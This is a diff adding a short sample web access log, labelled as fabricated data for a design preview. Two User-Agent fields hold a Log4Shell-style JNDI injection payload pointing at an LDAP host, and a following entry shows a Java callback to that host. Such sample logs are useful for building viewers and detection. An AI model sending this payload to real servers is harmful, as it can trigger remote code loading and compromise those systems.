@@ -1,0 +1,9 @@
+192.0.2.14 - - [02/Nov/2026:03:13:51 +0000] "GET /index.html HTTP/1.1" 200 4312 "-" "Mozilla/5.0"
+198.51.100.23 - - [02/Nov/2026:03:14:19 +0000] "POST /login HTTP/1.1" 302 512 "-" "Mozilla/5.0"
+203.0.113.9 - - [02/Nov/2026:03:14:58 +0000] "GET /health HTTP/1.1" 200 15 "-" "curl/8.4.0"
+203.0.113.9 - - [02/Nov/2026:03:15:02 +0000] "GET /admin/export HTTP/1.1" 403 289 "-" "curl/8.4.0"
+203.0.113.9 - - [02/Nov/2026:03:15:44 +0000] "GET /search?q=test HTTP/1.1" 200 812 "-" "${jndi:ldap://198.51.100.44:1389/a}"
+198.51.100.44 - - [02/Nov/2026:03:15:45 +0000] "GET /a HTTP/1.1" 200 612 "-" "Java/1.8.0_181"
+192.0.2.14 - - [02/Nov/2026:03:16:07 +0000] "GET /assets/style.css HTTP/1.1" 200 9021 "-" "Mozilla/5.0"
+203.0.113.9 - - [02/Nov/2026:03:16:31 +0000] "POST /api/v1/query HTTP/1.1" 500 133 "-" "${jndi:ldap://198.51.100.44:1389/b}"
+# SAMPLE DATA - fabricated for the design preview, not from a real system
